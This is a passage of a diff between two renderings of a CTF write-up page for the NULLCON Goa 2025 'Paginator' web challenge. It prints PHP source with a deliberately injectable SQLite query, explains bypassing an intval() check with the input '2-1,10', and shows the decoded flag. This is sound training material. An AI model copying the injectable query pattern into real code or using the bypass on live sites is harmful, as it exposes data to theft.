pages (title, content) VALUES (&#x27;Page 9&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 10&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">&#125; <span class="keyword">catch</span>(<span class="built_in">Exception</span> <span class="variable">$e</span>) &#123;</span><br><span class="line">  <span class="comment">//var_dump($e);</span></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;p&#x27;</span>]) &amp;&amp; <span class="title function_ invoke__">str_contains</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;p&#x27;</span>], <span class="string">&quot;,&quot;</span>)) &#123;</span><br><span class="line">  [<span class="variable">$min</span>, <span class="variable">$max</span>] = <span class="title function_ invoke__">explode</span>(<span class="string">&quot;,&quot;</span>,<span class="variable">$_GET</span>[<span class="string">&#x27;p&#x27;</span>]);</span><br><span class="line">  <span class="keyword">if</span>(<span class="title function_ invoke__">intval</span>(<span class="variable">$min</span>) &lt;= <span class="number">1</span> ) &#123;</span><br><span class="line">    <span class="keyword">die</span>(<span class="string">&quot;This post is not accessible...&quot;</span>);</span><br><span class="line">  &#125;</span><br><span class="line">  <span class="keyword">try</span> &#123;</span><br><span class="line">    <span class="variable">$q</span> = <span class="string">&quot;SELECT * FROM pages WHERE id &gt;= <span class="subst">$min</span> AND id &lt;= <span class="subst">$max</span>&quot;</span>;</span><br><span class="line">    <span class="variable">$result</span> = <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">query</span>(<span class="variable">$q</span>);</span><br><span class="line">    <span class="keyword">while</span> (<span class="variable">$row</span> = <span class="variable">$result</span>-&gt;<span class="title function_ invoke__">fetchArray</span>(SQLITE3_ASSOC)) &#123;</span><br><span class="line">      <span class="keyword">echo</span> <span class="variable">$row</span>[<span class="string">&#x27;title&#x27;</span>] . <span class="string">&quot; (ID=&quot;</span>. <span class="variable">$row</span>[<span class="string">&#x27;id&#x27;</span>] . <span class="string">&quot;) has content: \&quot;&quot;</span> . <span class="variable">$row</span>[<span class="string">&#x27;content&#x27;</span>] . <span class="string">&quot;\&quot;&lt;br&gt;&quot;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;<span class="keyword">catch</span>(<span class="built_in">Exception</span> <span class="variable">$e</span>) &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="string">&quot;Try harder!&quot;</span>;</span><br><span class="line">  &#125;</span><br><span class="line">&#125; <span class="keyword">else</span> &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="string">&quot;Try harder!&quot;</span>;</span><br><span class="line">&#125;</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line"></span><br></pre></td></tr></table></figure>
 <ul>
 <li>The code creates an sqlite3 db and inserts the base64  encoded flag into table <code>1</code> and other posts.</li>
 </ul>
-<pre><code class="language-php">$db = new SQLite3('/tmp/db.db');
-try {
-  $db-&gt;exec(&quot;CREATE TABLE pages (id INTEGER PRIMARY KEY, title TEXT UNIQUE, content TEXT)&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Flag', '&quot; . base64_encode($FLAG) . &quot;')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 1', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 2', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 3', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 4', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 5', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 6', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 7', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 8', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 9', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 10', 'This is not a flag, but just a boring page.')&quot;);
-} 
-</code></pre>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$db</span> = <span class="keyword">new</span> <span class="title class_">SQLite3</span>(<span class="string">&#x27;/tmp/db.db&#x27;</span>);</span><br><span class="line"><span class="keyword">try</span> &#123;</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;CREATE TABLE pages (id INTEGER PRIMARY KEY, title TEXT UNIQUE, content TEXT)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Flag&#x27;, &#x27;&quot;</span> . <span class="title function_ invoke__">base64_encode</span>(<span class="variable">$FLAG</span>) . <span class="string">&quot;&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 1&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 2&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 3&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 4&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 5&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 6&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 7&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 8&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 9&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 10&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">&#125; </span><br></pre></td></tr></table></figure>
 <ul>
 <li>The code below checks if <code>GET</code> param <code>p</code> is set and also if it contains the char <code>,</code>.Then, it splits the value with func <code>explode</code> based on the delimiter <code>,</code>.These numbers are tagged with variable <code>min</code> and <code>max</code>.It also checks if the min value is lesser that 1 after parsing it with the <code>intval()</code> function and if lesser or equal to 1, it raises the <code>post is not accessible</code> and close the script.</li>
 </ul>
-<pre><code class="language-php">if(isset($_GET['p']) &amp;&amp; str_contains($_GET['p'], &quot;,&quot;)) {
-  [$min, $max] = explode(&quot;,&quot;,$_GET['p']);
-  if(intval($min) &lt;= 1 ) {
-    die(&quot;This post is not accessible...&quot;);
-  }
-</code></pre>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;p&#x27;</span>]) &amp;&amp; <span class="title function_ invoke__">str_contains</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;p&#x27;</span>], <span class="string">&quot;,&quot;</span>)) &#123;</span><br><span class="line">  [<span class="variable">$min</span>, <span class="variable">$max</span>] = <span class="title function_ invoke__">explode</span>(<span class="string">&quot;,&quot;</span>,<span class="variable">$_GET</span>[<span class="string">&#x27;p&#x27;</span>]);</span><br><span class="line">  <span class="keyword">if</span>(<span class="title function_ invoke__">intval</span>(<span class="variable">$min</span>) &lt;= <span class="number">1</span> ) &#123;</span><br><span class="line">    <span class="keyword">die</span>(<span class="string">&quot;This post is not accessible...&quot;</span>);</span><br><span class="line">  &#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Later, the min and max variables are passed to the sqlite3 statement which is vulnerable to sqli.</li>
 </ul>
-<pre><code class="language-php">try {
-    $q = &quot;SELECT * FROM pages WHERE id &gt;= $min AND id &lt;= $max&quot;;
-    $result = $db-&gt;query($q);
-    while ($row = $result-&gt;fetchArray(SQLITE3_ASSOC)) {
-      echo $row['title'] . &quot; (ID=&quot;. $row['id'] . &quot;) has content: \&quot;&quot; . $row['content'] . &quot;\&quot;&lt;br&gt;&quot;;
-    }
-  }catch(Exception $e) {
-    echo &quot;Try harder!&quot;;
-  }
-} else {
-    echo &quot;Try harder!&quot;;
-}
-</code></pre>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">try</span> &#123;</span><br><span class="line">    <span class="variable">$q</span> = <span class="string">&quot;SELECT * FROM pages WHERE id &gt;= <span class="subst">$min</span> AND id &lt;= <span class="subst">$max</span>&quot;</span>;</span><br><span class="line">    <span class="variable">$result</span> = <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">query</span>(<span class="variable">$q</span>);</span><br><span class="line">    <span class="keyword">while</span> (<span class="variable">$row</span> = <span class="variable">$result</span>-&gt;<span class="title function_ invoke__">fetchArray</span>(SQLITE3_ASSOC)) &#123;</span><br><span class="line">      <span class="keyword">echo</span> <span class="variable">$row</span>[<span class="string">&#x27;title&#x27;</span>] . <span class="string">&quot; (ID=&quot;</span>. <span class="variable">$row</span>[<span class="string">&#x27;id&#x27;</span>] . <span class="string">&quot;) has content: \&quot;&quot;</span> . <span class="variable">$row</span>[<span class="string">&#x27;content&#x27;</span>] . <span class="string">&quot;\&quot;&lt;br&gt;&quot;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;<span class="keyword">catch</span>(<span class="built_in">Exception</span> <span class="variable">$e</span>) &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="string">&quot;Try harder!&quot;</span>;</span><br><span class="line">  &#125;</span><br><span class="line">&#125; <span class="keyword">else</span> &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="string">&quot;Try harder!&quot;</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>We need to pass in value <code>1</code> to get the flag which we can do easily by fooling the intval() function.<code>intval()</code> return the first number it spots in a situation where the remaining characters are alphabets or mathematical symbols. e.g</li>
 </ul>
-<pre><code class="language-zsh">php &gt; echo intval('2-1');
-2                                                               
-php &gt;
-
-</code></pre>
+<figure class="highlight zsh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">php &gt; <span class="built_in">echo</span> intval(<span class="string">&#x27;2-1&#x27;</span>);</span><br><span class="line">2                                                               </span><br><span class="line">php &gt;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Our query will be something like <code>2-1,10</code>, sqlite3 also calculates mathematical expressions passed to it.Sqlite3 will calculate <code>2-1</code> to <code>1</code> and render the flag.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/792a4d79-1984-4ee9-96a1-c9b109fd098b" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/792a4d79-1984-4ee9-96a1-c9b109fd098b'><img src="https://github.com/user-attachments/assets/792a4d79-1984-4ee9-96a1-c9b109fd098b" alt="image"></p>
 <ul>
 <li>Base64 decoded flag-: <code>ENO{SQL1_W1th_0uT_C0mm4_W0rks_SomeHow!}</code></li>
 </ul>
-<pre><code class="language-pwsh">▓   HP       ❯  echo &quot;RU5Pe1NRTDFfVzF0aF8wdVRfQzBtbTRfVzBya3NfU29tZUhvdyF9&quot; | base64 -d
-ENO{SQL1_W1th_0uT_C0mm4_W0rks_SomeHow!}
-▓   HP       ❯
-</code></pre>
+<figure class="highlight pwsh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">▓   HP       ❯  <span class="built_in">echo</span> <span class="string">&quot;RU5Pe1NRTDFfVzF0aF8wdVRfQzBtbTRfVzBya3NfU29tZUhvdyF9&quot;</span> | base64 <span class="literal">-d</span></span><br><span class="line">ENO&#123;SQL1_W1th_0uT_C0mm4_W0rks_SomeHow!&#125;</span><br><span class="line">▓   HP       ❯</span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="references">REFERENCES-:</h3>
+<h3 id="references"><a href="#references" class="headerlink" title="references"></a>REFERENCES-:</h3>
 <ul>
 <li><a target="_blank" rel="noopener" href="https://security.stackexchange.com/questions/39849/does-bcrypt-have-a-maximum-password-length">Bcrypt's password length</a></li>
 <li><a target="_blank" rel="noopener" href="https://webpy.org/docs/0.3/templetor">Templetor code evaluation</a></li>
 </ul>
 <hr>
-
-              
-              <section class="more-writeups" aria-labelledby="more-writeups-title">
-  <div class="mw-head">
-    <h2 id="more-writeups-title">More Writeups</h2>
-    <a class="mw-all" href="/#ctf-competitions">All CTF Competitions &rarr;</a>
-  </div>
-  <div class="mw-grid">
-<a class="mw-card" href="/posts/ctf/PG/DC-1.html" title="DC 1">
-  <span class="mw-tag">PG</span>
-  <span class="mw-title">DC 1</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/PG/Dawn.html" title="Dawn">
-  <span class="mw-tag">PG</span>
-  <span class="mw-title">Dawn</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/PG/inclusiveness.html" title="inclusiveness">
-  <span class="mw-tag">PG</span>
-  <span class="mw-title">inclusiveness</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/PG/photographer.html" title="photographer">
-  <span class="mw-tag">PG</span>
-  <span class="mw-title">photographer</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/PG/potato.html" title="potato">
-  <span class="mw-tag">PG</span>
-  <span class="mw-title">potato</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-<a class="mw-card" href="/posts/ctf/PG/pwned1.html" title="pwned1">
-  <span class="mw-tag">PG</span>
-  <span class="mw-title">pwned1</span>
-  <span class="mw-arrow" aria-hidden="true">&rarr;</span>
-</a>
-  </div>
-  
-</section>
-              
-              <footer class="site-foot">
-                <span>&copy; 2027 SENSEIXENUS</span>
-                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
-              </footer>
-            </section>
-          </div>
-
-        </div>
-      </main>
-    </div>
-  </div>
-
-  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
-
-  <nav class="taskbar" aria-label="Taskbar">
-    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
-      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
-    </button>
-    <span class="tb-sep" aria-hidden="true"></span>
-    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
-      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
-      <span class="task-label">File Explorer</span>
-    </button>
-
-    <div class="tray">
-      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
-        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
-        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
-      </button>
-      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
-      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
-    </div>
-  </nav>
-
-  <div class="start-menu" id="startMenu" aria-hidden="true">
-    <div class="sm-left">
-      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
-      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
-      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
-      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
-      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
-      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
-      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
-    </div>
-    <div class="sm-right">
-      <div class="sm-user">
-        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
-        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
-      </div>
-      <div class="sm-sep" aria-hidden="true"></div>
-      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
-      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
-      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
-      <div class="sm-shutdown">
-        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
-      </div>
-    </div>
-  </div>
-
-  <div class="modal" id="closeModal" aria-hidden="true">
-    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
-      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
-      <div class="dialog-body">
-        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
-        <div>
-          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
-          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
-        </div>
-      </div>
-      <div class="dialog-actions">
-        <button class="btn" type="button" data-close-modal>Cancel</button>
-        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
-      </div>
-    </div>
-  </div>
-
-  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
-    <div class="shutdown-inner">
-      <div class="spinner" aria-hidden="true"></div>
-      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
-      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
-    </div>
-  </div>
-
-  <div class="toast" id="toast" role="status" aria-live="polite"></div>
-
-  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
-  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
-</body>
-</html>
+<div id="paginator"></div></div><div id="post-footer"><div id="pages"><div class="footer-link" style="width: 50%;text-align:right;border-right:1px #fe2 solid"><a href="/posts/ctf/BroncoCTF25/writeup.html">← Next CTF-: BRONCO CTF 2025</a></div><div class="footer-link" style="width: 50%;right:1px;border-left:1px #fe2 solid"><a href="/posts/ctf/TUCTF/writeup.html">CTF: TUCTF Prev →</a></div></div></div></div><div class="bottom-btn"><div><a class="i-top" id="to-top" onClick="scrolls.scrolltop();" title="To Top" style="opacity: 0; display: none;">∧ </a><a class="i-index" id="to-index" onClick="tocControl.change()" title="To Catalog"><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span></a><a class="i-color" id="color-mode" onClick="colorMode.change()" title="Change Theme"></a><a onclick="BgmControl()"><svg id="bgm-control" viewBox="0 0 30 34" fill="currentColor" style="width: 24px; transition: transform .3s;margin-top: 4px"><path d="M25.998 23.422V11.29h3.999v12.132h-3.999zM19.497 6.234h4.001v22.243h-4.001V6.234zM12.998.867h4v32.978h-4V.867zm-6.5 5.367h4.001v22.243H6.498V6.234zm-6.5 5.056h4v12.132h-4V11.29z"></path></svg><audio id="bgm" src="/audio/bgm.mp3" loop crossorigin="anonymous"> </audio></a></div></div></article><aside><div id="about"><a href="/" id="logo"><img src="/images/avatar.jpg" alt="root💀senseicat:~#" style="margin:0;border-radius:8px;"></a><h1 id="Dr"><a href="/">SENSEIXENUS</a></h1><div id="description"><p>Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.</p></div><div id="social-links"><a class="social" target="_blank" rel="noopener" href="https://github.com/SENSEiXENUS"><i class="fab fa-github" alt="GitHub"></i></a><a class="social" target="_blank" rel="noopener" href="https://twitter.com/sense1xenus"><i class="fab fa-twitter" alt="X"></i></a><a class="social" href="/atom.xml"><i class="fa fa-rss" alt="RSS"></i></a></div></div><div id="aside-block"><div id="toc-div"><h1>Catalog</h1><ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#ctf-nullcon-goa-2025"><span class="toc-number">1.</span> <span class="toc-text">CTF-: NULLCON GOA 2025</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#web"><span class="toc-number">2.</span> <span class="toc-text">Web</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#web-2"><span class="toc-number">3.</span> <span class="toc-text">WEB</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#bfail"><span class="toc-number">4.</span> <span class="toc-text">Bfail</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#temptation"><span class="toc-number">5.</span> <span class="toc-text">TEMPTATION</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#cooking-up-the-payload"><span class="toc-number">6.</span> <span class="toc-text">Cooking up the payload</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#paginator"><span class="toc-number">7.</span> <span class="toc-text">Paginator</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#references"><span class="toc-number">8.</span> <span class="toc-text">REFERENCES-:</span></a></li></ol></div></div><footer><nobr>Published with <a target="_blank" rel="noopener" href="http://hexo.io">Hexo</a></nobr><wbr><nobr> Theme <a target="_blank" rel="noopener" href="https://github.com/Yue-plus/hexo-theme-arknights">Arknights</a></nobr><wbr><nobr> by <a target="_blank" rel="noopener" href="https://github.com/Yue-plus">Yue_plus</a></nobr></footer></aside></main><canvas id="canvas-dust"></canvas><script defer src="/js/slide.js"></script></body></html>
